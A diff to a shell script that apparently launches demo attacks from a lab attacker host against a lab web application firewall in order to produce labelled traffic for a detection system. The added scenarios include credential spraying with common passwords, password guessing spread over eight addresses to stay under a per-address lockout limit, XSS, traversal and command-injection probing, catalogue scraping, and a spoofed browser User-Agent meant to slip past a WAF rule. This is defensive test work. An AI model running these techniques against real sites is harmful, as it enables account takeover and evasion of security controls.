@@ -21,6 +21,8 @@ mkdir -p "$STATE_DIR"
 scenario="${1:?scenario id required}"
 case "$scenario" in
   web-sqli-probe | net-portscan | net-ssh-guessing | web-content-discovery | web-bruteforce-login) ;;
+  web-xss-probe | web-path-traversal | web-command-injection) ;;
+  web-credential-spraying | web-distributed-guessing | web-catalog-scraping) ;;
   *)
     echo "demo_attack.sh: scenario not implemented: $scenario" >&2
     python3 "$PY" write "$STATE_FILE" \
@@ -72,7 +74,19 @@ a=$(cat "$NEXT_ATK")
 { [ "$a" -lt 100 ] || [ "$a" -gt 199 ]; } && a=100
 echo $((a + 1)) >"$NEXT_ATK"
 atk="10.77.10.$a"
-if ! ssh_ atk01 "sudo ip addr add $atk/24 dev ens3 2>/dev/null; \
+attackers="$atk"
+
+# The distributed attack uses eight addresses at once: a block from 10.77.10.200-247, rotated like the
+# others. $atk (what the page follows) is the first of them.
+if [ "$scenario" = web-distributed-guessing ]; then
+  NEXT_BLOCK="$STATE_DIR/next_atk_block"
+  b=$(cat "$NEXT_BLOCK" 2>/dev/null || echo 200)
+  { [ "$b" -lt 200 ] || [ "$b" -gt 240 ]; } && b=200
+  echo $((b + 8)) >"$NEXT_BLOCK"
+  atk="10.77.10.$b"
+  attackers=$(seq -s, -f '10.77.10.%.0f' "$b" $((b + 7)))
+fi
+if ! ssh_ atk01 "for ip in ${attackers//,/ }; do sudo ip addr add \$ip/24 dev ens3 2>/dev/null; done; \
   sudo ip route replace 10.77.30.10/32 via 10.77.10.1 dev ens3 src $atk"; then
   put '{"state": "error", "error": "could not give ATK01 a fresh attacker address"}'
   exit 1
@@ -87,11 +101,7 @@ ssh_ usr01 "for ip in $bg1 $bg2; do
     setsid nohup python3 /tmp/benign_personas_v2.py >/tmp/bg_\$ip.log 2>&1 </dev/null &
 done" >/dev/null 2>&1
 
-# 2. watchdog (exits on its own once the run ends; stops ATK01 if the run overruns its cap)
-(cd "$REPO" && setsid nohup uv run --offline afw scenario watchdog \
-  >"$STATE_DIR/watchdog.log" 2>&1 </dev/null & disown)
-
-# 3. begin (operator "demo-trigger" -> generator string carries that marker, matched by
+# 2. begin (operator "demo-trigger" -> generator string carries that marker, matched by
 #    ml/run_evaluation.is_demo as a second, independent check alongside purpose=demo)
 run_id=$(cd "$REPO" && uv run --offline afw scenario begin "$scenario" demo-trigger \
   --notes "dashboard demo attack; bg $bg1,$bg2" 2>/dev/null | head -1 | cut -d' ' -f1)
@@ -100,6 +110,24 @@ if [ -z "$run_id" ]; then
   exit 1
 fi
 put "{\"state\": \"running\", \"scenario\": $(esc "$scenario"), \"run_id\": $(esc "$run_id"), \"attacker\": \"$atk\", \"benign\": [\"$bg1\", \"$bg2\"]}"
+
+# 3. watchdog (only after begin: it exits at once when no run is active. Exits on its own once the
+#    run ends; stops ATK01 if the run overruns its cap)
+(cd "$REPO" && setsid nohup uv run --offline afw scenario watchdog \
+  >"$STATE_DIR/watchdog.log" 2>&1 </dev/null & disown)
+
+# ffuf names itself in every request and the WAF blocks that name (rule 913100) whatever the request
+# does. A real attacker hides it, so these runs send a browser's name (sqlmap: --random-agent). What
+# gets caught is then the attack, not the tool.
+BROWSER='Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0'
+
+# Probe strings (traffic/attack_payloads) tried in each query parameter, 2 requests/s, about 40 s.
+probe_with() {
+  scp -F "$SSH_CFG" "$REPO/traffic/attack_payloads/$1" "$REPO/traffic/attack_payloads/params.txt" \
+    atk01:/tmp/ >/dev/null 2>&1
+  ssh_ atk01 "timeout 120 ffuf -u 'https://10.77.30.10/cars?PARAM=PROBE' -H 'User-Agent: $BROWSER' -k -t 2 -rate 2 -mc all \
+    -w /tmp/$1:PROBE -enc PROBE:urlencode -w /tmp/params.txt:PARAM" >/dev/null 2>&1 || true
+}
 
 # 4. the attack tool itself, from ATK01, against WAF01 only (docs/TEAM_ATTACK_QUICKSTART.md)
 case "$scenario" in
@@ -132,9 +160,45 @@ case "$scenario" in
       done; done'"'"'' >/dev/null 2>&1 || true
     ;;
   web-content-discovery)
-    ssh_ atk01 'timeout 240 ffuf -u "https://10.77.30.10/FUZZ" \
-      -w /home/afw/wordlists/content/common.txt -k -t 20 -rate 30 -mc all \
-      -o /tmp/ffuf_demo.json -of json' >/dev/null 2>&1 || true
+    ssh_ atk01 "timeout 240 ffuf -u https://10.77.30.10/FUZZ -H 'User-Agent: $BROWSER' \
+      -w /home/afw/wordlists/content/common.txt -k -t 20 -rate 30 -mc all" >/dev/null 2>&1 || true
+    ;;
+  web-xss-probe) probe_with xss.txt ;;
+  web-path-traversal) probe_with traversal.txt ;;
+  web-command-injection) probe_with command.txt ;;
+  web-credential-spraying)
+    # Two common passwords tried across twelve accounts: no single account fails often.
+    ssh_ atk01 'timeout 120 bash -s' >/dev/null 2>&1 <<'ATTACK' || true
+for p in Winter2026 Password1; do
+  for u in admin root test info support sales manager office backup guest webmaster accounts; do
+    curl -sk -m 5 -o /dev/null -X POST -H 'Content-Type: application/json' \
+      -d "{\"username\":\"$u\",\"password\":\"$p\"}" https://10.77.30.10/login
+    sleep 2
+  done
+done
+ATTACK
+    ;;
+  web-distributed-guessing)
+    # One account, eight addresses, four guesses each: every address stays under the per-address limit
+    # of five failures (docs/engineering/DISTRIBUTED_GUESSING.md).
+    ssh_ atk01 "timeout 120 bash -s ${attackers//,/ }" >/dev/null 2>&1 <<'ATTACK' || true
+for ip in "$@"; do
+  (for n in 1 2 3 4; do
+    curl -sk -m 5 -o /dev/null --interface "$ip" -X POST -H 'Content-Type: application/json' \
+      -d "{\"username\":\"admin\",\"password\":\"guess-$ip-$n\"}" https://10.77.30.10/login
+    sleep 8
+  done) &
+  sleep 0.5
+done
+wait
+ATTACK
+    ;;
+  web-catalog-scraping)
+    # Harvests the public catalogue: every request is valid, so no rule or signature matches. Only the
+    # behaviour is unusual, which by design is watched, not blocked (ADR-047).
+    ssh_ atk01 "for i in \$(seq 12); do seq 1 40; done >/tmp/car_ids.txt
+      timeout 120 ffuf -u https://10.77.30.10/cars/FUZZ -H 'User-Agent: $BROWSER' \
+        -w /tmp/car_ids.txt -k -t 3 -rate 6 -mc all" >/dev/null 2>&1 || true
     ;;
 esac
 
@@ -143,11 +207,11 @@ ssh_ atk01 "sudo ip route del 10.77.30.10/32 2>/dev/null" >/dev/null 2>&1 || tru
 # 5. end, benign tail, capture (purpose=demo — never evidence), validate
 (cd "$REPO" && uv run --offline afw scenario end "$run_id") >/dev/null 2>&1
 put "{\"state\": \"capturing\", \"scenario\": $(esc "$scenario"), \"run_id\": $(esc "$run_id"), \"benign\": [\"$bg1\", \"$bg2\"]}"
-sleep 300
+sleep "${AFW_DEMO_TAIL_S:-300}" # shortened only by scripts/measure_demo_attacks.py
 
 manifest="/tmp/${run_id}.json"
 (cd "$REPO" && uv run --offline afw scenario manifest "$run_id" "$manifest" \
-  --benign "$bg1,$bg2") >/dev/null 2>&1
+  --benign "$bg1,$bg2" --attacker "$attackers") >/dev/null 2>&1
 scp -F "$SSH_CFG" "$manifest" ctrl01:/tmp/ >/dev/null 2>&1
 
 dataset_id="demo-${scenario#*-}-$(date -u +%Y%m%d)-$$"
